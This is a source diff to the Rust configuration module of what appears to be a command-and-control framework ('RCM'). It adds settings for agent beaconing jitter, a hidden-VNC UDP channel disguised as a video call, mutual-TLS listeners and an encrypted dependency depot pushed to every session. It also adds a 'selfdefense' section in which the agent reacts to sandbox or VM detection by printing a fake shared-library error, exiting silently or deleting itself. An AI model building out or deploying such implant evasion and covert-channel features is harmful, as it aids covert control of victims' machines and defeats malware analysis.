@@ -3,11 +3,11 @@
 // logging, evasion and Windows FFI code paths.
 //
 // Loading model:
-//   1. Start from the embedded defaults (`Config::default()`).
-//   2. If the RCM_CONFIG environment variable names a file, or a config.toml
-//      exists in the working directory, parse it and overlay it: any key the
-//      file omits keeps its default (serde's `#[serde(default)]` handling).
-//   3. Parse errors are returned as descriptive `Err` values - never panic.
+// 1. Start from the embedded defaults (`Config::default()`).
+// 2. If the RCM_CONFIG environment variable names a file, or a config.toml
+// exists in the working directory, parse it and overlay it: any key the
+// file omits keeps its default (serde's `#[serde(default)]` handling).
+// 3. Parse errors are returned as descriptive `Err` values - never panic.
 //
 // `config()` hands out a process-wide `&'static Config` initialized from
 // `load_or_default()` on first use. Long-running binaries therefore run with
@@ -52,6 +52,14 @@ pub struct ServerConfig {
     pub http_body_limit_bytes: usize,
     /// Max concurrent sessions accepted by one listener.
     pub listener_max_sessions: usize,
+    /// Client-certificate policy for the TLS and WSS C2 listeners:
+    /// "require" (default) - mTLS: the agent must present a certificate
+    /// signed by the pinned private CA, otherwise the
+    /// TLS handshake is rejected before any protocol
+    /// byte is exchanged.
+    /// "none" - server-auth only; no client cert requested.
+    /// Any other value fails safe to "require".
+    pub tls_client_auth: String,
     /// Capacity of the per-session command channel.
     pub session_command_channel: usize,
     /// Length of the generated initial operator password (characters).
@@ -66,6 +74,16 @@ pub struct ServerConfig {
     pub extensions_dir: String,
     /// Directory containing server-side modules (.rhai scripts).
     pub modules_dir: String,
+    /// UDP port of the encrypted fast channel (HVNC video / screen / A-V
+    /// dataplane, masqueraded as a video call). 0 disables the feature
+    /// and agents keep using the TLS channel for everything.
+    pub hvnc_udp_port: u16,
+    /// Bind address of the fast-channel UDP socket.
+    pub hvnc_udp_bind: String,
+    /// Public host/IP agents dial for the fast channel. Empty = fall back
+    /// to , then the machine hostname (same box as the
+    /// panels by default).
+    pub hvnc_udp_host: String,
 }
 
 impl Default for ServerConfig {
@@ -79,6 +97,7 @@ impl Default for ServerConfig {
             http_prune_idle_secs: 3600,
             http_body_limit_bytes: 50 * 1024 * 1024,
             listener_max_sessions: 1024,
+            tls_client_auth: "require".to_string(),
             session_command_channel: 100,
             audit_operator_password_len: 24,
             registration_hmac_window_secs: 300,
@@ -86,6 +105,9 @@ impl Default for ServerConfig {
             max_virtual_sessions: 64,
             extensions_dir: "./extensions".to_string(),
             modules_dir: "./modules".to_string(),
+            hvnc_udp_port: 4445,
+            hvnc_udp_bind: "0.0.0.0".to_string(),
+            hvnc_udp_host: String::new(),
         }
     }
 }
@@ -153,7 +175,9 @@ impl Default for TransferConfig {
 pub struct RcmConfig {
     /// Base directory for collected-output storage roots.
     pub storage_base: String,
-    /// Tool name stamped into RCM envelopes and log paths.
+    /// Tool identity stamped into custody actors and the Section-13
+    /// logs/<tool>/ folder (used as "<tool_name>-server"). The XML
+    /// envelope root stays the spec-fixed "RCM" .
     pub tool_name: String,
     /// RCM spec version emitted into generated XML envelopes.
     pub spec_version: String,
@@ -167,6 +191,8 @@ pub struct RcmConfig {
     pub log_rotate_bytes: u64,
     /// Extension used when a screenshot arrives without one.
     pub screenshot_default_ext: String,
+    /// Directory of pre-staged python wheels served at /wheelhouse/ (offline installs).
+    pub wheelhouse_dir: String,
     /// toolspecific component used when sanitization leaves it empty.
     pub fallback_toolspecific: String,
 }
@@ -183,6 +209,7 @@ impl Default for RcmConfig {
             log_rotate_bytes: 16 * 1024 * 1024,
             screenshot_default_ext: "png".to_string(),
             fallback_toolspecific: "shot".to_string(),
+            wheelhouse_dir: "/opt/rcm/wheelhouse".to_string(),
         }
     }
 }
@@ -224,9 +251,12 @@ impl Default for LoggingConfig {
 pub struct AgentConfig {
     /// Default beacon interval baked into fresh agent builds (seconds).
     pub default_sleep_secs: u64,
-    /// Lower jitter bound as a percentage of the sleep interval.
+    /// Lower extra-jitter bound as a percentage of the sleep interval.
+    /// Applied by the agent's check-in sleep math ON TOP of the
+    /// builder-baked C2Config millisecond jitter; 0 = no extra jitter.
     pub jitter_min_pct: u32,
-    /// Upper jitter bound as a percentage of the sleep interval.
+    /// Upper extra-jitter bound as a percentage of the sleep interval.
+    /// Must be >= jitter_min_pct; 0 = no extra jitter.
     pub jitter_max_pct: u32,
     /// Tasks requested per check-in when the server does not say otherwise.
     pub default_task_batch_size: u32,
@@ -252,8 +282,10 @@ impl Default for AgentConfig {
     fn default() -> Self {
         Self {
             default_sleep_secs: 60,
-            jitter_min_pct: 10,
-            jitter_max_pct: 20,
+            // Default 0/0: the builder-baked millisecond jitter alone
+            // decides, matching the behavior before these keys were wired.
+            jitter_min_pct: 0,
+            jitter_max_pct: 0,
             default_task_batch_size: 10,
             backoff_cap_secs: 300,
             connect_timeout_secs: 15,
@@ -267,6 +299,22 @@ impl Default for AgentConfig {
     }
 }
 
+impl AgentConfig {
+    /// Extra check-in sleep jitter as a (min_ms, max_ms) range over the
+    /// given base sleep, from jitter_min_pct/jitter_max_pct. Both zero
+    /// (the default) yields (0, 0) - no extra jitter. The bounds are
+    /// clamped into order so an inverted config cannot panic the RNG
+    /// range in the sleep math.
+    pub fn jitter_pct_bounds_ms(&self, base_ms: u64) -> (u64, u64) {
+        let min = u64::from(self.jitter_min_pct.min(self.jitter_max_pct));
+        let max = u64::from(self.jitter_max_pct.max(self.jitter_min_pct));
+        (
+            base_ms.saturating_mul(min) / 100,
+            base_ms.saturating_mul(max) / 100,
+        )
+    }
+}
+
 // ── Evasion ─────────────────────────────────────────────────────────────────
 
 /// Evasion configuration namespace retained for forward compatibility.
@@ -274,6 +322,75 @@ impl Default for AgentConfig {
 #[cfg_attr(not(agent_build), derive(Deserialize))]
 #[cfg_attr(not(agent_build), serde(default))]
 pub struct EvasionConfig {}
+
+// ── Self-defense (sandbox decoy) ─────────────────────────────────────────────
+
+/// Runtime environment variables overriding the [selfdefense] section.
+/// Builder-baked C2Config values (builder --sandbox-policy/--decoy-message)
+/// win over both; see src/agent/evasion/detection.rs resolve_sandbox_decision.
+use crate::strcrypt_rt;
+
+pub fn env_sandbox_policy() -> String { strcrypt::aes_str!("RCM_SANDBOX_POLICY") }
+pub fn env_decoy_message() -> String { strcrypt::aes_str!("RCM_DECOY_MESSAGE") }
+
+/// Policy values accepted for sandbox_policy / RCM_SANDBOX_POLICY.
+pub const SANDBOX_POLICIES: [&str; 4] = ["decoy", "quiet-exit", "self-remove", "ignore"];
+
+/// Built-in decoy message: a plausible dynamic-linker failure. This is the
+/// exact text run_decoy() has always printed on Linux; Windows operators who
+/// want the historical VCRUNTIME140.dll text set decoy_message accordingly.
+pub const DEFAULT_DECOY_MESSAGE: &str =
+    "error: while loading shared libraries: libssl.so.1.1: cannot open shared object file: No such file or directory";
+
+/// True when `p` names one of the four supported sandbox policies.
+pub fn is_valid_sandbox_policy(p: &str) -> bool {
+    SANDBOX_POLICIES.contains(&p)
+}
+
+/// What the agent does when a pre-flight environment check trips
+/// (VM/sandbox battery, parent allowlist, execution guardrails, anti-debug
+/// battery). The effective values are resolved at runtime with the
+/// precedence builder-baked C2Config > RCM_* environment > this section >
+/// embedded defaults (detection.rs::resolve_sandbox_decision).
+#[derive(Debug, Clone, PartialEq)]
+#[cfg_attr(not(agent_build), derive(Deserialize))]
+#[cfg_attr(not(agent_build), serde(default))]
+pub struct SelfDefenseConfig {
+    /// Policy for sandbox/VM detection trips:
+    /// "decoy" - print decoy_message to stderr, exit 1 (default)
+    /// "quiet-exit" - exit 0, no output
+    /// "self-remove" - best-effort delete of the agent binary, exit 0
+    /// "ignore" - return without exiting; the battery result is discarded
+    pub sandbox_policy: String,
+    /// Message printed to stderr under the "decoy" policy. Any string is
+    /// accepted; an empty message turns "decoy" into a silent exit(1).
+    pub decoy_message: String,
+}
+
+impl Default for SelfDefenseConfig {
+    fn default() -> Self {
+        Self {
+            sandbox_policy: "decoy".to_string(),
+            decoy_message: DEFAULT_DECOY_MESSAGE.to_string(),
+        }
+    }
+}
+
+impl SelfDefenseConfig {
+    /// Fail-fast validation for the file layer: the policy must name one of
+    /// the four supported behaviors. The message is free-form (empty is
+    /// legal - it makes the decoy quiet), so only the policy can fail.
+    pub fn validate(&self) -> Result<(), String> {
+        if !is_valid_sandbox_policy(&self.sandbox_policy) {
+            return Err(format!(
+                "[selfdefense] sandbox_policy '{}' is not one of: {}",
+                self.sandbox_policy,
+                SANDBOX_POLICIES.join(", ")
+            ));
+        }
+        Ok(())
+    }
+}
 
 // ── Windows FFI constants ───────────────────────────────────────────────────
 
@@ -306,7 +423,11 @@ pub struct FfiWindowsConfig {
     pub process_all_access: u32,
     /// CREATE_SUSPENDED process creation flag.
     pub create_suspended: u32,
-    /// INFINITE wait timeout.
+    /// Wait timeout (ms) for the post-migration WaitForSingleObject in
+    /// migrate.rs. The default is a BOUNDED 3000 ms, not the Win32 INFINITE
+    /// constant: the wait exists only to give the spawned process time to
+    /// lock its image file, and an unbounded wait would hang a failed
+    /// migration forever. Set 0xFFFF_FFFF for a true INFINITE wait.
     pub infinite: u32,
     /// WAIT_TIMEOUT wait result.
     pub wait_timeout: u32,
@@ -332,7 +453,9 @@ impl Default for FfiWindowsConfig {
             page_noaccess: 0x01,
             process_all_access: 0x001F_0FFF,
             create_suspended: 0x0000_0004,
-            infinite: 0xFFFF_FFFF,
+            // Bounded 3 s default (see the field doc): matches the wait
+            // migrate.rs has always used; 0xFFFF_FFFF opts into INFINITE.
+            infinite: 3000,
             wait_timeout: 0x0000_0102,
             wait_object_0: 0x0000_0000,
             token_query: 0x0008,
@@ -348,9 +471,13 @@ impl Default for FfiWindowsConfig {
 #[cfg_attr(not(agent_build), derive(Deserialize))]
 #[cfg_attr(not(agent_build), serde(default))]
 pub struct CryptoConfig {
-    /// Hash used for RCM fingerprint values (spec mandates md5 for v1).
+    /// Hash used for RCM fingerprint uid values (spec mandates md5 for v1;
+    /// sha1/sha256 are accepted, unknown values fall back to md5).
     pub fingerprint_hash: String,
-    /// Hashes computed for collected-file integrity manifests.
+    /// Hashes computed for collected-file integrity sidecars, in emission
+    /// order. md5 and sha256 map onto the fixed Table 2 fields (v1 spec)
+    /// and are always computed; further listed algorithms are appended as
+    /// extra `<hash type="...">` elements.
     pub file_hash_algorithms: Vec<String>,
 }
 
@@ -358,11 +485,39 @@ impl Default for CryptoConfig {
     fn default() -> Self {
         Self {
             fingerprint_hash: "md5".to_string(),
+            // Exactly the v1 Table 2 pair: the default sidecar output is
+            // byte-identical to a build without this wiring.
             file_hash_algorithms: vec![
-                "sha256".to_string(),
-                "sha1".to_string(),
                 "md5".to_string(),
+                "sha256".to_string(),
             ],
+        }
+    }
+}
+
+// ── Dependency depot ─────────────────────────────────────────────────────────
+
+/// Modular dependency depot settings (server side). The RCM_DEP_* environment
+/// variables override these TOML keys; see src/server/deps.rs for the
+/// validation rules (fail-fast at startup, bad variable named).
+#[derive(Debug, Clone, PartialEq)]
+#[cfg_attr(not(agent_build), derive(Deserialize))]
+#[cfg_attr(not(agent_build), serde(default))]
+pub struct DepsConfig {
+    /// Depot root directory (index.json + deps/<id>/<version>.blob).
+    pub depot_dir: String,
+    /// Blob cipher: "aes256gcm" (default) or "xchacha20poly1305".
+    pub cipher: String,
+    /// Dependency ids pushed to every new session on open (id or id@version).
+    pub preload: Vec<String>,
+}
+
+impl Default for DepsConfig {
+    fn default() -> Self {
+        Self {
+            depot_dir: "/opt/rcm/depot".to_string(),
+            cipher: "aes256gcm".to_string(),
+            preload: Vec::new(),
         }
     }
 }
@@ -381,8 +536,10 @@ pub struct Config {
     pub logging: LoggingConfig,
     pub agent: AgentConfig,
     pub evasion: EvasionConfig,
+    pub selfdefense: SelfDefenseConfig,
     pub ffi_windows: FfiWindowsConfig,
     pub crypto: CryptoConfig,
+    pub deps: DepsConfig,
 }
 
 impl Default for Config {
@@ -394,8 +551,10 @@ impl Default for Config {
             logging: LoggingConfig::default(),
             agent: AgentConfig::default(),
             evasion: EvasionConfig::default(),
+            selfdefense: SelfDefenseConfig::default(),
             ffi_windows: FfiWindowsConfig::default(),
             crypto: CryptoConfig::default(),
+            deps: DepsConfig::default(),
         }
     }
 }
@@ -433,9 +592,13 @@ pub fn load_from_file(path: &Path) -> Result<Config, String> {
     let text = std::fs::read_to_string(path).map_err(|e| {
         format!("failed to read config file '{}': {}", path.display(), e)
     })?;
-    toml::from_str(&text).map_err(|e| {
+    let cfg: Config = toml::from_str(&text).map_err(|e| {
         format!("failed to parse config file '{}': {}", path.display(), e)
-    })
+    })?;
+    cfg.selfdefense.validate().map_err(|e| {
+        format!("invalid config file '{}': {}", path.display(), e)
+    })?;
+    Ok(cfg)
 }
 
 /// Agent variant: agents never read operator config files, so this is a
@@ -531,6 +694,7 @@ http_prune_interval_secs = {http_prune_interval_secs} # how often the HTTP liste
 http_prune_idle_secs = {http_prune_idle_secs} # idle age after which an HTTP session is pruned (seconds)
 http_body_limit_bytes = {http_body_limit_bytes} # HTTP request body cap for C2 and API routers (bytes)
 listener_max_sessions = {listener_max_sessions} # max concurrent sessions accepted by one listener
+tls_client_auth = "{tls_client_auth}" # client-certificate policy for TLS/WSS C2 listeners: "require" = mTLS against the pinned CA (default), "none" = server-auth only
 session_command_channel = {session_command_channel} # capacity of the per-session command channel
 audit_operator_password_len = {audit_operator_password_len} # length of the generated initial operator password (characters)
 registration_hmac_window_secs = {registration_hmac_window_secs} # freshness window for registration HMAC timestamps (seconds, both ways)
@@ -538,6 +702,9 @@ seen_hmac_prune_threshold = {seen_hmac_prune_threshold} # prune the replay-cache
 max_virtual_sessions = {max_virtual_sessions} # max virtual (pivot child) sessions per parent session
 extensions_dir = "{extensions_dir}" # directory containing agent extensions (.rhai scripts)
 modules_dir = "{modules_dir}" # directory containing server-side modules (.rhai scripts)
+hvnc_udp_port = {hvnc_udp_port} # encrypted fast channel UDP port (0 = disabled; agents fall back to TLS)
+hvnc_udp_bind = "{hvnc_udp_bind}" # fast-channel UDP bind address
+hvnc_udp_host = "{hvnc_udp_host}" # public fast-channel host ("" =  / hostname)
 
 [transfer]
 max_file_size_bytes = {max_file_size_bytes} # max size of a single transferred file (bytes)
@@ -555,7 +722,7 @@ download_chunk_sleep_ms = {download_chunk_sleep_ms} # pace between chunks on the
 
 [rcm]
 storage_base = "{storage_base}" # base directory for collected-output storage roots
-tool_name = "{tool_name}" # tool name stamped into RCM envelopes and log paths
+tool_name = "{tool_name}" # tool identity stamped into custody actors and log paths (used as "<tool_name>-server")
 spec_version = "{spec_version}" # RCM spec version emitted into generated XML envelopes
 meta_cache_cap = {meta_cache_cap} # capacity of the sidecar metadata cache (FIFO eviction beyond this)
 chunk_slots = {chunk_slots} # number of concurrent chunk-assembly slots per package
@@ -572,8 +739,8 @@ cleanup_interval_secs = {cleanup_interval_secs} # how often the background clean
 
 [agent]
 default_sleep_secs = {default_sleep_secs} # default beacon interval baked into fresh agent builds (seconds)
-jitter_min_pct = {jitter_min_pct} # lower jitter bound as a percentage of the sleep interval
-jitter_max_pct = {jitter_max_pct} # upper jitter bound as a percentage of the sleep interval
+jitter_min_pct = {jitter_min_pct} # extra check-in jitter lower bound, percent of the sleep interval; the builder-baked C2Config ms jitter applies first, this widens the sleep further (0 = no extra jitter)
+jitter_max_pct = {jitter_max_pct} # extra check-in jitter upper bound, percent of the sleep interval (0 = no extra jitter)
 default_task_batch_size = {default_task_batch_size} # tasks requested per check-in when the server does not say otherwise
 backoff_cap_secs = {backoff_cap_secs} # cap for exponential reconnect backoff (seconds)
 connect_timeout_secs = {connect_timeout_secs} # TCP/TLS connect timeout for the agent HTTP transport (seconds)
@@ -596,15 +763,24 @@ page_execute_read = {page_execute_read} # PAGE_EXECUTE_READ memory protection
 page_noaccess = {page_noaccess} # PAGE_NOACCESS memory protection
 process_all_access = {process_all_access} # PROCESS_ALL_ACCESS desired access mask
 create_suspended = {create_suspended} # CREATE_SUSPENDED process creation flag
-infinite = {infinite} # INFINITE wait timeout
+infinite = {infinite} # post-migration WaitForSingleObject timeout (ms); bounded 3000 by default so a failed spawn cannot hang the old process forever - 0xFFFFFFFF = true INFINITE
 wait_timeout = {wait_timeout} # WAIT_TIMEOUT wait result
 wait_object_0 = {wait_object_0} # WAIT_OBJECT_0 wait result
 token_query = {token_query} # TOKEN_QUERY desired access for token inspection
 se_debug_name = "{se_debug_name}" # name of the debug privilege (SE_DEBUG_NAME)
 
 [crypto]
-fingerprint_hash = "{fingerprint_hash}" # hash used for RCM fingerprint values (spec mandates md5 for v1)
-file_hash_algorithms = [{algos}] # hashes computed for collected-file integrity manifests
+fingerprint_hash = "{fingerprint_hash}" # hash for RCM fingerprint uid values (spec mandates md5 for v1; sha1/sha256 accepted, unknown falls back to md5)
+file_hash_algorithms = [{algos}] # hashes for collected-file integrity sidecars, in emission order; md5+sha256 are the fixed v1 Table 2 pair, further algorithms are appended as extra <hash type="..."> elements
+
+[deps]
+depot_dir = "{depot_dir}" # dependency depot root (index.json + deps/<id>/<version>.blob); RCM_DEPOT_DIR overrides
+cipher = "{dep_cipher}" # blob cipher: "aes256gcm" or "xchacha20poly1305"; RCM_DEP_CIPHER overrides
+preload = [{preload}] # dependency ids pushed to every new session on open; RCM_DEP_PRELOAD overrides
+
+[selfdefense]
+sandbox_policy = "{sd_policy}" # behavior when a sandbox/VM pre-flight check trips: "decoy" = print decoy_message to stderr + exit 1, "quiet-exit" = silent exit 0, "self-remove" = best-effort delete of the agent binary + exit 0, "ignore" = keep running; RCM_SANDBOX_POLICY overrides
+decoy_message = "{sd_message}" # stderr text for the "decoy" policy (any string; empty = silent exit 1); RCM_DECOY_MESSAGE overrides
 "##,
         api_bind_addr = c.server.api_bind_addr,
         api_port = c.server.api_port,
@@ -614,6 +790,7 @@ file_hash_algorithms = [{algos}] # hashes computed for collected-file integrity 
         http_prune_idle_secs = c.server.http_prune_idle_secs,
         http_body_limit_bytes = c.server.http_body_limit_bytes,
         listener_max_sessions = c.server.listener_max_sessions,
+        tls_client_auth = c.server.tls_client_auth,
         session_command_channel = c.server.session_command_channel,
         audit_operator_password_len = c.server.audit_operator_password_len,
         registration_hmac_window_secs = c.server.registration_hmac_window_secs,
@@ -621,6 +798,9 @@ file_hash_algorithms = [{algos}] # hashes computed for collected-file integrity 
         max_virtual_sessions = c.server.max_virtual_sessions,
         extensions_dir = c.server.extensions_dir,
         modules_dir = c.server.modules_dir,
+        hvnc_udp_port = c.server.hvnc_udp_port,
+        hvnc_udp_bind = c.server.hvnc_udp_bind,
+        hvnc_udp_host = c.server.hvnc_udp_host,
         max_file_size_bytes = c.transfer.max_file_size_bytes,
         max_total_file_size_bytes = c.transfer.max_total_file_size_bytes,
         max_chunk_b64_bytes = c.transfer.max_chunk_b64_bytes,
@@ -676,6 +856,15 @@ file_hash_algorithms = [{algos}] # hashes computed for collected-file integrity 
         se_debug_name = c.ffi_windows.se_debug_name,
         fingerprint_hash = c.crypto.fingerprint_hash,
         algos = algos,
+        depot_dir = c.deps.depot_dir,
+        dep_cipher = c.deps.cipher,
+        preload = c.deps.preload
+            .iter()
+            .map(|p| format!("\"{}\"", p))
+            .collect::<Vec<_>>()
+            .join(", "),
+        sd_policy = c.selfdefense.sandbox_policy,
+        sd_message = c.selfdefense.decoy_message,
     )
 }
 
@@ -710,9 +899,14 @@ mod tests {
         assert!(c.agent.jitter_min_pct <= c.agent.jitter_max_pct);
         assert_eq!(c.rcm.spec_version, "2.1");
         assert_eq!(c.ffi_windows.image_nt_signature, 0x4550);
-        assert_eq!(c.ffi_windows.infinite, 0xFFFF_FFFF);
+        // Bounded 3 s default: matches the migrate.rs wait that always
+        // existed; 0xFFFF_FFFF opts into a true INFINITE wait.
+        assert_eq!(c.ffi_windows.infinite, 3000);
         assert_eq!(c.crypto.fingerprint_hash, "md5");
         assert!(!c.crypto.file_hash_algorithms.is_empty());
+        assert_eq!(c.deps, DepsConfig::default());
+        assert_eq!(c.deps.cipher, "aes256gcm");
+        assert!(c.deps.preload.is_empty());
     }
 
     #[test]
@@ -733,6 +927,23 @@ mod tests {
         let f = tmp_file("");
         let c = load_from_file(f.path()).expect("empty file loads");
         assert_eq!(c, Config::default());
+    }
+
+    #[test]
+    fn jitter_pct_bounds_ms_math() {
+        // Default 0/0: no extra jitter (matches pre-wiring behavior).
+        let c = AgentConfig::default();
+        assert_eq!(c.jitter_pct_bounds_ms(60_000), (0, 0));
+        // Percentage of the base sleep, min/max ordered.
+        let c = AgentConfig { jitter_min_pct: 10, jitter_max_pct: 25, ..AgentConfig::default() };
+        assert_eq!(c.jitter_pct_bounds_ms(60_000), (6_000, 15_000));
+        // An inverted config is clamped into order, never a reversed range.
+        let c = AgentConfig { jitter_min_pct: 25, jitter_max_pct: 10, ..AgentConfig::default() };
+        assert_eq!(c.jitter_pct_bounds_ms(60_000), (6_000, 15_000));
+        // Saturating: huge percentages cannot overflow.
+        let c = AgentConfig { jitter_min_pct: 0, jitter_max_pct: u32::MAX, ..AgentConfig::default() };
+        let (_lo, hi) = c.jitter_pct_bounds_ms(u64::MAX / 2);
+        assert!(hi > 0);
     }
 
     #[test]
@@ -793,6 +1004,41 @@ mod tests {
         write_template(&path).expect("write template");
         let c = load_from_file(&path).expect("written template parses");
         assert_eq!(c, Config::default());
+    }
+
+    #[test]
+    fn selfdefense_defaults_and_overlay() {
+        let c = Config::default();
+        assert_eq!(c.selfdefense.sandbox_policy, "decoy");
+        assert_eq!(c.selfdefense.decoy_message, DEFAULT_DECOY_MESSAGE);
+        // Partial overlay: only the policy is set, the message keeps default.
+        let f = tmp_file("[selfdefense]\nsandbox_policy = \"quiet-exit\"\n");
+        let c = load_from_file(f.path()).expect("selfdefense overlay loads");
+        assert_eq!(c.selfdefense.sandbox_policy, "quiet-exit");
+        assert_eq!(c.selfdefense.decoy_message, DEFAULT_DECOY_MESSAGE);
+        // An empty decoy message is legal (silent decoy).
+        let f = tmp_file("[selfdefense]\ndecoy_message = \"\"\n");
+        let c = load_from_file(f.path()).expect("empty decoy message loads");
+        assert_eq!(c.selfdefense.decoy_message, "");
+    }
+
+    #[test]
+    fn selfdefense_invalid_policy_fails_load() {
+        for bad in ["decoys", "DECOY", "quiet_exit", "selfremove", ""] {
+            let f = tmp_file(&format!("[selfdefense]\nsandbox_policy = \"{}\"\n", bad));
+            let err = load_from_file(f.path())
+                .expect_err("unknown sandbox_policy must fail the load");
+            assert!(err.contains("sandbox_policy"), "got: {}", err);
+            assert!(err.contains("decoy"), "error lists valid values: {}", err);
+        }
+        // Every supported policy loads.
+        for ok in SANDBOX_POLICIES {
+            let f = tmp_file(&format!("[selfdefense]\nsandbox_policy = \"{}\"\n", ok));
+            let c = load_from_file(f.path()).expect("supported policy loads");
+            assert_eq!(c.selfdefense.sandbox_policy, ok);
+        }
+        assert!(is_valid_sandbox_policy("self-remove"));
+        assert!(!is_valid_sandbox_policy("self_remove"));
     }
 
     #[test]
